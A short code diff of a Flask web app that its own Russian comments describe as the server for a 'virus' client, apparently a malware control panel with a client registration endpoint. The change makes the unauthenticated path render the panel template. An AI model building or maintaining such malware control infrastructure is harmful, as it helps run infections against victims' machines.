@@ -29,7 +29,7 @@ def login():
             session['logged_in'] = True
             return redirect(url_for('index'))
         return "Неверный пароль, лох"
-    return render_template('login.html')
+    return render_template('panel.html')
 
 # --- API ДЛЯ КЛИЕНТА (ВИРУСА) ---
 @app.route('/api/register', methods=['POST'])
